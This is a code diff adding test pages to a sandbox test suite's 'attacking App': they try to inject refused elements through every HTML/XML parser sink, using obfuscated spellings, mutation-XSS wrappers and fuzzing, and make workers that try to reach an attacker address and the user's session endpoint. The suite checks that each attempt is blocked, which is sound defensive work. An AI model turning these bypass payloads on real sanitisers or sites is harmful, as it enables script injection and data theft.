@@ -563,6 +563,670 @@ const Pasting = () => {
 export const Route = createFileRoute("/")({ component: Pasting });
 `;
 
+/**
+ * Writes markup every way a page can, through every sink of the HTML and
+ * XML parsers, past the compiler (the names it refuses are spelled so it
+ * can't read them). Markup naming a nested document, a link, a refresh
+ * or a base is refused however it is spelled, cased, nested or wrapped,
+ * in each sink; a fuzzed run parses each string the frame lets through
+ * and checks that the parsers made none of those elements of it; single
+ * cases try what a list can't (markup made of text, written out and
+ * parsed again, split across two writes, policies of the page's own, a
+ * `blob:` read as a document); and markup the frame lets through that
+ * asks for the attacker's address (images, media, styles, fonts, a form,
+ * links, a script, SVG's references) reaches nothing. Says what got
+ * through, and how many windows the frame holds after it.
+ */
+const markupPage = (
+  attacker: string
+): string => `import { createFileRoute } from "@tanstack/react-router";
+import { useEffect, useState } from "react";
+
+const unread = (...parts: string[]): string => parts.join("");
+const attacker = "${attacker}";
+const inner = unread("inner", "HTML");
+const outer = unread("outer", "HTML");
+const char = (code: number): string => String.fromCodePoint(code);
+const XHTML = "http://www.w3.org/1999/xhtml";
+const nestedTags = [
+  unread("ifr", "ame"),
+  unread("fr", "ame"),
+  unread("frame", "set"),
+  unread("obj", "ect"),
+  unread("emb", "ed"),
+  unread("fenced", "frame"),
+  unread("por", "tal"),
+];
+const refusedTags = [...nestedTags, unread("li", "nk"), unread("me", "ta"), unread("ba", "se")];
+const refused = new Set(refusedTags);
+
+interface Policy {
+  createHTML: (text: string) => unknown;
+  createScriptURL: (text: string) => unknown;
+  createScript: (text: string) => unknown;
+}
+const types = Reflect.get(window, "trustedTypes") as {
+  defaultPolicy: Policy | null;
+  createPolicy: (name: string, rules: object) => Policy;
+};
+
+/** Each way of spelling a tag a parser might read as it, or a scanner might miss. */
+const spellings = (tag: string): string[] => [
+  tag,
+  tag.toUpperCase(),
+  [...tag].map((letter, at) => (at % 2 === 0 ? letter.toUpperCase() : letter)).join(""),
+  tag + char(9),
+  tag + char(10),
+  tag + char(12),
+  tag + char(13),
+  tag + " ",
+  tag + "/",
+  // Control characters after a name, which WebKit's XML parser ends one at.
+  tag + char(0),
+  tag + char(1),
+  tag + char(11),
+  tag + char(31),
+  tag + char(127),
+  "x:" + tag,
+];
+
+/** An element so spelled, in XHTML's namespace when an XML parser reads it. */
+const element = (spelled: string): string =>
+  "<" + spelled + ' xmlns="' + XHTML + '" xmlns:x="' + XHTML + '" name="made"></' + spelled + ">";
+
+const sty = unread("sty", "le");
+/** Markup around markup, as sanitiser bypasses wrap it. */
+const wrappers: Record<string, (markup: string) => string> = {
+  svg: (markup) => "<svg>" + markup + "</svg>",
+  foreignObject: (markup) => "<svg><foreignObject>" + markup + "</foreignObject></svg>",
+  math: (markup) => "<math><mtext>" + markup + "</mtext></math>",
+  annotation: (markup) => '<math><annotation-xml encoding="text/html">' + markup + "</annotation-xml></math>",
+  template: (markup) => "<template>" + markup + "</template>",
+  table: (markup) => "<table>" + markup + "</table>",
+  select: (markup) => "<select><option>" + markup + "</option></select>",
+  comment: (markup) => "<!--" + markup + "-->",
+  noscript: (markup) => '<noscript><p title="</noscript>' + markup + '"></p></noscript>',
+  styleBreak: (markup) => "<svg></p><" + sty + '><a id="</' + sty + ">" + markup + '"></a></svg>',
+};
+
+type Sink = (markup: string, holder: HTMLElement, shadow: ShadowRoot) => void;
+const adoptRoot = (holder: HTMLElement, parsed: Document): void => {
+  if (parsed.documentElement !== null) {
+    holder.append(document.adoptNode(parsed.documentElement));
+  }
+};
+/** Every sink of the parsers a page reaches, each into the live document. */
+const sinks = (holder: HTMLElement): Record<string, Sink> => {
+  const all: Record<string, Sink> = {
+    innerHTML: (markup) => {
+      Reflect.set(holder, inner, markup);
+    },
+    outerHTML: (markup) => {
+      const child = document.createElement("div");
+      holder.append(child);
+      Reflect.set(child, outer, markup);
+    },
+    insertAdjacentHTML: (markup) => holder.insertAdjacentHTML("beforeend", markup),
+    shadowInnerHTML: (markup, _, shadow) => {
+      Reflect.set(shadow, inner, markup);
+    },
+    documentWrite: (markup) => document.write(markup),
+    contextualFragment: (markup) => holder.append(document.createRange().createContextualFragment(markup)),
+    domParserHtml: (markup) => adoptRoot(holder, new DOMParser().parseFromString(markup, "text/html")),
+    domParserXhtml: (markup) => adoptRoot(holder, new DOMParser().parseFromString(markup, "application/xhtml+xml")),
+    domParserSvg: (markup) => adoptRoot(holder, new DOMParser().parseFromString(markup, "image/svg+xml")),
+    domParserXml: (markup) => adoptRoot(holder, new DOMParser().parseFromString(markup, "text/xml")),
+    htmlDocument: (markup) => {
+      const made = document.implementation.createHTMLDocument("");
+      Reflect.set(made.body, inner, markup);
+      holder.append(document.adoptNode(made.body));
+    },
+    template: (markup) => {
+      const template = document.createElement("template");
+      Reflect.set(template, inner, markup);
+      holder.append(document.importNode(template.content, true));
+    },
+  };
+  // Only a method the browser has can be tried.
+  if (typeof Reflect.get(holder, unread("setHTML", "Unsafe")) === "function") {
+    all.setHTMLUnsafe = (markup) => {
+      Reflect.apply(Reflect.get(holder, unread("setHTML", "Unsafe")) as () => void, holder, [markup]);
+    };
+    all.shadowSetHTMLUnsafe = (markup, _, shadow) => {
+      Reflect.apply(Reflect.get(shadow, unread("setHTML", "Unsafe")) as () => void, shadow, [markup]);
+    };
+  }
+  return all;
+};
+
+/** Every refused tag, every spelling, every wrapper, every sink: what got through. */
+const matrix = (holder: HTMLElement, shadow: ShadowRoot): { tried: number; through: string[] } => {
+  const through: string[] = [];
+  let tried = 0;
+  const attempt = (key: string, sink: Sink, markup: string): void => {
+    tried += 1;
+    try {
+      sink(markup, holder, shadow);
+      through.push(key);
+    } catch {
+      // Refused.
+    }
+    holder.replaceChildren();
+    shadow.replaceChildren();
+  };
+  for (const [sinkName, sink] of Object.entries(sinks(holder))) {
+    for (const tag of refusedTags) {
+      for (const spelled of spellings(tag)) {
+        attempt(sinkName + " " + JSON.stringify(spelled), sink, element(spelled));
+        // Every wrapper of every spelling through the first sink, of the
+        // plain name through the others.
+        for (const [wrapperName, wrap] of Object.entries(wrappers)) {
+          if (sinkName === "innerHTML" || spelled === tag) {
+            attempt(sinkName + " " + wrapperName + " " + JSON.stringify(spelled), sink, wrap(element(spelled)));
+          }
+        }
+      }
+    }
+  }
+  return { tried, through };
+};
+
+/** The local names of every element under a root, inside templates too. */
+const namesIn = (root: ParentNode): string[] => {
+  const names: string[] = [];
+  const all = root.querySelectorAll("*");
+  for (let at = 0; at < all.length; at += 1) {
+    const found = all.item(at);
+    names.push(found.localName.toLowerCase());
+    if (found instanceof HTMLTemplateElement) {
+      names.push(...namesIn(found.content));
+    }
+  }
+  return names;
+};
+
+/**
+ * Strings made of refused names (cased, broken up) and the pieces that
+ * confuse parsers, from a fixed seed: each the frame lets through is
+ * parsed inertly, and none may make an element it refuses markup for.
+ */
+const fuzz = (): { tried: number; through: number; made: string[] } => {
+  // Park and Miller's generator: whole numbers below 2^53 throughout.
+  let state = 20_261_201;
+  const random = (below: number): number => {
+    state = (state * 48_271) % 2_147_483_647;
+    return state % below;
+  };
+  const junk = ["", "", "", char(0), char(1), char(11), char(173), "&#114;", "-", ":"];
+  const name = (): string => {
+    const tag = refusedTags[random(refusedTags.length)] ?? "";
+    const cased = [...tag].map((letter) => (random(2) === 0 ? letter.toUpperCase() : letter)).join("");
+    const at = random(cased.length + 1);
+    return cased.slice(0, at) + (junk[random(junk.length)] ?? "") + cased.slice(at);
+  };
+  const pieces = [
+    "<", "</", "<!", "<?", "/", ">", "/>", char(9), char(10), char(12), char(13), " ", char(0), char(11), char(160),
+    ":", "x:", "=", '"', "'", "&#", "&lt;", "<!--", "-->", "<![CDATA[", "]]>", "<!DOCTYPE r [", "]>", "ENTITY",
+    "<svg>", "</svg>", "<math>", "<mtext>", "<template>", "<noscript>", "<textarea>", "<title>", "<xmp>",
+    "<foreignObject>", '<annotation-xml encoding="text/html">', "<table>", "<select>", "<p>", "</p>",
+    ' xmlns="' + XHTML + '"',
+  ];
+  const parsers: ((text: string) => ParentNode)[] = [
+    (text) => {
+      const template = document.createElement("template");
+      Reflect.set(template, inner, text);
+      return template.content;
+    },
+    (text) => new DOMParser().parseFromString(text, "text/html"),
+    (text) => new DOMParser().parseFromString(text, "application/xhtml+xml"),
+  ];
+  const runs = 3000;
+  const made: string[] = [];
+  let through = 0;
+  for (let run = 0; run < runs; run += 1) {
+    let text = "";
+    const length = 1 + random(10);
+    for (let piece = 0; piece < length; piece += 1) {
+      const kind = random(4);
+      text += kind === 0 ? name() : kind === 1 ? "<" + name() : (pieces[random(pieces.length)] ?? "");
+    }
+    for (const parse of parsers) {
+      let parsed: ParentNode;
+      try {
+        parsed = parse(text);
+      } catch {
+        continue;
+      }
+      through += 1;
+      if (namesIn(parsed).some((found) => refused.has(found))) {
+        made.push(JSON.stringify(text));
+      }
+    }
+  }
+  return { tried: runs * parsers.length, through, made };
+};
+
+const settled = async (target: EventTarget, through: string, stopped: string): Promise<void> =>
+  await new Promise<void>((resolve, reject) => {
+    target.addEventListener(through, () => resolve());
+    target.addEventListener(stopped, () => reject(new Error(stopped)));
+  });
+
+/** What a list of names can't try. */
+const singles = async (holder: HTMLElement): Promise<Record<string, string>> => {
+  const tag = nestedTags[0] ?? "";
+  const nested = (): number => document.querySelectorAll(nestedTags.join(",")).length + window.length;
+  const outcome = async (run: () => unknown): Promise<string> => {
+    try {
+      await run();
+      return nested() === 0 ? "through, nothing nested" : "through, nested";
+    } catch {
+      return "refused";
+    } finally {
+      holder.replaceChildren();
+    }
+  };
+  const blob = URL.createObjectURL(new Blob([element(tag)], { type: "text/html" }));
+  return {
+    // Markup set as text, then handed to the parser.
+    textAsMarkup: await outcome(() => {
+      holder.textContent = "<" + tag + ">";
+      Reflect.set(holder, inner, holder.textContent);
+    }),
+    // Parsed with scripting off, written out and parsed again with it on,
+    // as mutation XSS gets past a sanitiser: refused, or written out with
+    // its brackets escaped, so nothing nested either way.
+    reparsed: (await outcome(() => {
+      const parsed = new DOMParser().parseFromString(
+        '<noscript><p title="&lt;/noscript&gt;&lt;' + tag + '&gt;"></p></noscript>',
+        "text/html"
+      );
+      Reflect.set(holder, inner, "<div>" + Reflect.get(parsed.body, inner) + "</div>");
+      Reflect.set(holder, inner, Reflect.get(holder, inner));
+    })).replace("refused", "through, nothing nested"),
+    // Half a tag in each of two writes: each parsed on its own.
+    split: await outcome(() => {
+      Reflect.set(holder, inner, "<" + tag.slice(0, 3));
+      holder.insertAdjacentHTML("beforeend", tag.slice(3) + ">");
+    }),
+    // A control character inside a tag's name, across which no parser
+    // joins one.
+    controlInName: await outcome(() => {
+      Reflect.set(holder, inner, "<" + tag.slice(0, 2) + char(1) + tag.slice(2) + ">");
+      adoptRoot(holder, new DOMParser().parseFromString("<" + tag.slice(0, 2) + char(11) + tag.slice(2) + ' xmlns="' + XHTML + '"/>', "application/xhtml+xml"));
+    }),
+    // A reference in a tag's name, which no parser decodes there.
+    referenceInName: await outcome(() => {
+      Reflect.set(holder, inner, "<" + tag.slice(0, 2) + "&#" + (tag.codePointAt(2) ?? 0) + ";" + tag.slice(3) + ">");
+    }),
+    // An element that would take a document by attribute once made.
+    srcdocAfterCreation: await outcome(() => {
+      const made = document.createElement(tag);
+      made.setAttribute("srcdoc", element(tag));
+      holder.append(made);
+    }),
+    // The frame's own policy, called directly: what it returns for what
+    // it refuses is empty. And policies of the page's own.
+    policyMarkup: String(types.defaultPolicy?.createHTML(element(tag))).includes(tag) ? "kept" : "dropped",
+    ownPolicy: await outcome(() => types.createPolicy("mine", { createHTML: (text: string) => text })),
+    secondDefault: await outcome(() => types.createPolicy("default", { createHTML: (text: string) => text })),
+    policyOutsideAddress: String(types.defaultPolicy?.createScriptURL(attacker + "/markup-script-address")).includes(attacker) ? "kept" : "dropped",
+    policyBlobAddress: String(types.defaultPolicy?.createScriptURL(blob)) === blob ? "kept" : "dropped",
+    scriptFromString: await outcome(() => types.defaultPolicy?.createScript("1")),
+    // An XML entity whose text is markup, declared as a general and as a
+    // parameter entity.
+    entity: await outcome(() =>
+      new DOMParser().parseFromString(
+        '<!DOCTYPE r [<!ENTITY e "&#60;' + tag + " xmlns='" + XHTML + "'/&#62;\\">]><r>&e;</r>",
+        "text/xml"
+      )
+    ),
+    parameterEntity: await outcome(() =>
+      new DOMParser().parseFromString(
+        '<!DOCTYPE r [<!ENTITY % p "x"><!ENtity e "y">]><r/>',
+        "text/xml"
+      )
+    ),
+    // Markup in a blob, read as a document: no request, so no parser.
+    blobAsDocument: await outcome(async () => {
+      const request = new XMLHttpRequest();
+      request.responseType = "document";
+      request.open("GET", blob);
+      const done = settled(request, "load", "error");
+      request.send();
+      await done;
+      if (request.responseXML !== null) {
+        holder.append(document.adoptNode(request.responseXML.documentElement));
+      }
+    }),
+    blobFetch: await outcome(async () => await fetch(blob)),
+  };
+};
+
+/**
+ * Markup the frame lets through, asking for the attacker's address every
+ * way one can: no request may reach it. Waits for what loads to settle.
+ */
+const loads = async (holder: HTMLElement): Promise<void> => {
+  const to = (marker: string): string => attacker + "/markup-" + marker;
+  Reflect.set(
+    holder,
+    inner,
+    [
+      '<img alt="" src="' + to("img") + '">',
+      '<img alt="" srcset="' + to("srcset") + ' 1x">',
+      '<picture><source srcset="' + to("picture") + '"><img alt=""></picture>',
+      '<video src="' + to("video") + '"></video>',
+      '<video poster="' + to("poster") + '"></video>',
+      '<audio src="' + to("audio") + '"></audio>',
+      '<video><source src="' + to("source") + '"><track default src="' + to("track") + '"></video>',
+      '<input type="image" alt="" src="' + to("input") + '">',
+      '<svg><image href="' + to("svg-image") + '"></image></svg>',
+      '<svg><filter id="f"><feImage href="' + to("fe-image") + '"></feImage></filter><rect filter="url(#f)" width="9" height="9"></rect></svg>',
+      '<svg><use href="' + to("use") + '#a"></use></svg>',
+      '<svg><script href="' + to("svg-script") + '"></script></svg>',
+      "<" + sty + ">@import url(" + to("import") + ");</" + sty + ">",
+      "<" + sty + ">@font-face{font-family:m;src:url(" + to("font") + ")}p{font-family:m;background-image:url(" + to("background") + ")}</" + sty + "><p>m</p>",
+      "<div " + sty + '="background-image:url(' + to("inline") + ')">m</div>',
+      '<table background="' + to("table") + '"><tr><td>m</td></tr></table>',
+      '<form action="' + to("form") + '" method="post"><button>m</button></form>',
+      '<a href="' + to("top") + '" target="_top" ping="' + to("ping") + '">m</a>',
+      '<svg><a href="' + to("svg-link") + '" target="_top"><text>m</text></a></svg>',
+    ].join("")
+  );
+  // A script the parser makes from a fragment runs once inserted.
+  holder.append(document.createRange().createContextualFragment('<script src="' + to("script") + '"></script>'));
+  // An XML stylesheet and a document type at the attacker's address.
+  adoptRoot(holder, new DOMParser().parseFromString('<?xml-stylesheet type="text/xsl" href="' + to("xsl") + '"?><r/>', "text/xml"));
+  adoptRoot(holder, new DOMParser().parseFromString('<!DOCTYPE r SYSTEM "' + to("dtd") + '"><r/>', "text/xml"));
+  const targets = holder.querySelectorAll("button, a");
+  for (let at = 0; at < targets.length; at += 1) {
+    targets.item(at)?.dispatchEvent(new MouseEvent("click", { bubbles: true, cancelable: true }));
+  }
+  await new Promise((resolve) => setTimeout(resolve, 2000));
+};
+
+const Markup = () => {
+  const [outcome, setOutcome] = useState("");
+  useEffect(() => {
+    const holder = document.createElement("div");
+    const host = document.createElement("div");
+    document.body.append(holder, host);
+    const shadow = host.attachShadow({ mode: "open" });
+    void (async () => {
+      const tried = { matrix: matrix(holder, shadow), fuzz: fuzz(), singles: await singles(holder) };
+      await loads(holder);
+      setOutcome(JSON.stringify({ ...tried, windows: window.length }));
+    })();
+  }, []);
+  return (
+    <main>
+      <h1>Markup</h1>
+      <output aria-label="Markup">{outcome}</output>
+    </main>
+  );
+};
+export const Route = createFileRoute("/")({ component: Markup });
+`;
+
+/**
+ * Starts a worker every way a page can (classic and module, from `blob:`
+ * and `data:`, and from a network address, which an opaque origin never
+ * starts), each trying to reach out from inside: the attacker by fetch,
+ * XHR, a socket and an event stream; core with the person's session;
+ * eval; a script or module from a string or the attacker's address,
+ * with a Trusted Types policy of its own too; a worker of its own;
+ * storage; WebRTC; the page's document and windows. And WebAssembly, in
+ * the worker and the page: it compiles and runs, and changes none of
+ * that. Says what each did.
+ */
+const workersPage = (
+  attacker: string
+): string => `import { createFileRoute } from "@tanstack/react-router";
+import { useEffect, useState } from "react";
+
+const attacker = "${attacker}";
+/** A WebAssembly module of one function, add. */
+const wasm = [
+  0, 97, 115, 109, 1, 0, 0, 0, 1, 7, 1, 96, 2, 127, 127, 1, 127, 3, 2, 1, 0, 7, 7, 1, 3, 97, 100, 100, 0, 0, 10, 9, 1, 7,
+  0, 32, 0, 32, 1, 106, 11,
+];
+
+/**
+ * What runs inside each worker: its own source, sent as the worker's,
+ * so it reads nothing of this module's.
+ */
+const inside = async (outside: string, core: string, moduleBytes: number[]): Promise<void> => {
+  const scope = globalThis as unknown as Record<string, unknown>;
+  const out: Record<string, string> = {};
+  const tried = async (name: string, run: () => unknown): Promise<void> => {
+    try {
+      await run();
+      out[name] = "allowed";
+    } catch {
+      out[name] = "refused";
+    }
+  };
+  const settled = async (target: EventTarget, through: string, stopped: string): Promise<void> =>
+    await new Promise<void>((resolve, reject) => {
+      target.addEventListener(through, () => resolve());
+      target.addEventListener(stopped, () => reject(new Error(stopped)));
+    });
+  const call = (name: string, args: unknown[]): unknown =>
+    Reflect.apply(Reflect.get(scope, name) as (...args: unknown[]) => unknown, scope, args);
+  out.origin = String(scope.origin);
+  out.reach = ["document", "parent", "top", "opener", "localStorage", "RTCPeerConnection"]
+    .map((name) => typeof scope[name])
+    .join(",");
+  await tried("fetch", async () => await fetch(outside + "/worker-fetch"));
+  await tried("fetchCore", async () => await fetch(core + "/api/auth/get-session"));
+  await tried("request", async () => {
+    const request = new XMLHttpRequest();
+    request.open("GET", outside + "/worker-request");
+    const done = settled(request, "load", "error");
+    request.send();
+    await done;
+  });
+  await tried("socket", async () => await settled(new WebSocket(outside.replace("http", "ws") + "/worker-socket"), "open", "error"));
+  await tried("events", async () => await settled(new EventSource(outside + "/worker-events"), "open", "error"));
+  await tried("eval", () => (0, eval)("1"));
+  await tried("function", () => new Function("return 1")());
+  await tried("importScripts", () => call("importScripts", ["data:text/javascript,1"]));
+  await tried("dataImport", async () => await call("dynamicImport", ["data:text/javascript,export default 1"]));
+  await tried("nestedWorker", () => new Worker(URL.createObjectURL(new Blob(["1"], { type: "text/javascript" }))));
+  await tried("indexedDB", async () => await settled(indexedDB.open("probe"), "success", "error"));
+  // WebKit gives a worker a cache store of the frame's own opaque origin,
+  // which no other document reaches: what it held before is nothing.
+  try {
+    const before = (await caches.keys()).length;
+    await (await caches.open("probe")).put("https://probe.invalid/", new Response("left"));
+    out.caches = "own, " + before + " before";
+  } catch {
+    out.caches = "refused";
+  }
+  await tried("storage", async () => await navigator.storage.getDirectory());
+  // A policy of the worker's own, which its realm may make: the frame's
+  // policy still decides what runs.
+  try {
+    (scope.trustedTypes as { createPolicy: (name: string, rules: object) => unknown }).createPolicy("default", {
+      createScriptURL: (address: string) => address,
+      createScript: (code: string) => code,
+    });
+  } catch {
+    // None to make.
+  }
+  await tried("outsideScript", () => call("importScripts", [outside + "/worker-script"]));
+  await tried("outsideImport", async () => await call("dynamicImport", [outside + "/worker-import"]));
+  await tried("evalWithPolicy", () => (0, eval)("1"));
+  const { instance } = await WebAssembly.instantiate(new Uint8Array(moduleBytes));
+  out.wasm = String((instance.exports.add as (left: number, right: number) => number)(1, 2));
+  call("postMessage", [out]);
+};
+
+// A module's import() is written out as text: the compiler takes one only
+// of a module named in quotes.
+const source = "globalThis.dynamicImport = (address) => import(address);\\n(" + inside.toString() + ")(" + [attacker, location.origin, wasm].map((value) => JSON.stringify(value)).join(",") + ");";
+
+/** What a worker answered, or why it didn't. */
+const started = async (start: () => Worker): Promise<unknown> => {
+  let worker: Worker;
+  try {
+    worker = start();
+  } catch {
+    return "refused";
+  }
+  return await new Promise((resolve) => {
+    worker.addEventListener("message", (event) => resolve(event.data));
+    worker.addEventListener("error", () => resolve("never started"));
+    setTimeout(() => resolve("no answer"), 15_000);
+  });
+};
+
+const attempt = async (run: () => unknown): Promise<string> => {
+  try {
+    const result = await run();
+    return typeof result === "number" ? String(result) : "allowed";
+  } catch {
+    return "refused";
+  }
+};
+
+const run = async (): Promise<Record<string, unknown>> => {
+  const data = "data:text/javascript," + encodeURIComponent(source);
+  const blob = (): string => URL.createObjectURL(new Blob([source], { type: "text/javascript" }));
+  const bytes = new Uint8Array(wasm);
+  const add = (instance: WebAssembly.Instance): number =>
+    (instance.exports.add as (left: number, right: number) => number)(2, 3);
+  return {
+    classicData: await started(() => new Worker(data)),
+    moduleData: await started(() => new Worker(data, { type: "module" })),
+    classicBlob: await started(() => new Worker(blob())),
+    moduleBlob: await started(() => new Worker(blob(), { type: "module" })),
+    // The frame's own address: an opaque origin starts no worker from the network.
+    network: await started(() => new Worker(location.href)),
+    page: {
+      module: await attempt(() => add(new WebAssembly.Instance(new WebAssembly.Module(bytes)))),
+      instantiated: await attempt(async () => add((await WebAssembly.instantiate(bytes)).instance)),
+      streamed: await attempt(async () => await WebAssembly.compileStreaming(fetch(attacker + "/wasm-streamed"))),
+      eval: await attempt(() => (0, eval)("1")),
+      function: await attempt(() => new Function("return 1")()),
+      peer: typeof Reflect.get(window, "RTCPeerConnection"),
+    },
+  };
+};
+
+const Workers = () => {
+  const [outcome, setOutcome] = useState("");
+  useEffect(() => {
+    void run().then((results) => {
+      setOutcome(JSON.stringify(results));
+    });
+  }, []);
+  return (
+    <main>
+      <h1>Workers</h1>
+      <output aria-label="Workers">{outcome}</output>
+    </main>
+  );
+};
+export const Route = createFileRoute("/")({ component: Workers });
+`;
+
+/**
+ * Draws as popular chart, component and diagram libraries do in the
+ * browser, each through the sink they write with: a chart's box emptied
+ * and its tooltip written as markup (echarts), styles written into a
+ * \`<style>\` as markup (antd's CSS-in-JS), an SVG chart parsed as XML and
+ * its icons as markup (plotly), and a diagram's SVG, with its own styles
+ * and HTML labels, written as markup (mermaid). Says what each drew.
+ */
+const drawnPage = `import { createFileRoute } from "@tanstack/react-router";
+import { useEffect, useState } from "react";
+
+const unread = (...parts: string[]): string => parts.join("");
+const inner = unread("inner", "HTML");
+const sty = unread("sty", "le");
+const SVG = "http://www.w3.org/2000/svg";
+
+const drawn = (run: () => string): string => {
+  try {
+    return run();
+  } catch (error) {
+    return "failed: " + (error instanceof Error ? error.name : "thrown");
+  }
+};
+
+const draw = (host: HTMLElement): Record<string, string> => {
+  const box = (): HTMLElement => {
+    const made = document.createElement("div");
+    host.append(made);
+    return made;
+  };
+  return {
+    chartTooltip: drawn(() => {
+      const chart = box();
+      Reflect.set(chart, inner, "");
+      chart.append(document.createElement("canvas"));
+      const tooltip = box();
+      Reflect.set(
+        tooltip,
+        inner,
+        '<div ' + sty + '="margin:0"><span ' + sty + '="display:inline-block;width:10px;height:10px"></span><span>Mon</span><span ' + sty + '="float:right">120</span></div>'
+      );
+      return tooltip.querySelectorAll("span").length + " spans";
+    }),
+    componentStyles: drawn(() => {
+      const styles = document.createElement(sty);
+      Reflect.set(styles, inner, "[data-drawn]>span{color:rgb(1, 2, 3)}");
+      host.append(styles);
+      const button = box();
+      button.dataset.drawn = "";
+      const label = document.createElement("span");
+      label.textContent = "Save";
+      button.append(label);
+      return getComputedStyle(label).color;
+    }),
+    svgChart: drawn(() => {
+      const parsed = new DOMParser().parseFromString(
+        '<svg xmlns="' + SVG + '" width="90" height="50"><g class="bars"><path d="M0,50V10H20V50Z"/><path d="M30,50V20H50V50Z"/><path d="M60,50V30H80V50Z"/></g></svg>',
+        "image/svg+xml"
+      );
+      const chart = box();
+      chart.append(document.importNode(parsed.documentElement, true));
+      const icons = box();
+      Reflect.set(icons, inner, '<svg viewBox="0 0 10 10"><path d="M0,0L10,10"></path></svg>');
+      return chart.querySelectorAll("path").length + " bars, " + icons.querySelectorAll("path").length + " icon";
+    }),
+    diagram: drawn(() => {
+      const diagram = box();
+      Reflect.set(
+        diagram,
+        inner,
+        '<svg xmlns="' + SVG + '" id="drawn-diagram" viewBox="0 0 100 50"><' + sty + '>#drawn-diagram .node rect{fill:rgb(4, 5, 6)}</' + sty + '><g class="node"><rect width="40" height="20"></rect><foreignObject width="40" height="20"><div xmlns="http://www.w3.org/1999/xhtml"><span class="nodeLabel">Start</span></div></foreignObject></g><path marker-end="url(#drawn-arrow)" d="M40,10L60,10"></path><defs><marker id="drawn-arrow"><path d="M0,0L10,5L0,10z"></path></marker></defs></svg>'
+      );
+      const rect = diagram.querySelector("rect");
+      return (diagram.querySelector(".nodeLabel")?.textContent ?? "no label") + ", " + (rect === null ? "no node" : getComputedStyle(rect).fill);
+    }),
+  };
+};
+
+const Drawn = () => {
+  const [outcome, setOutcome] = useState("");
+  useEffect(() => {
+    const host = document.createElement("div");
+    document.body.append(host);
+    setOutcome(JSON.stringify(draw(host)));
+  }, []);
+  return (
+    <main>
+      <h1>Drawn</h1>
+      <output aria-label="Drawn">{outcome}</output>
+    </main>
+  );
+};
+export const Route = createFileRoute("/")({ component: Drawn });
+`;
+
 /** The attacking App's files: a page for each attack. */
 export const attackAppFiles = ({
   attacker,
@@ -579,6 +1243,9 @@ export const attackAppFiles = ({
     turn: turnPage({ attacker, turn }),
     pasting: pastingPage,
     injecting: injectingPage,
+    markup: markupPage(attacker),
+    workers: workersPage(attacker),
+    drawn: drawnPage,
   };
   return testApp(
     { name: "Attacks", tables: {} },
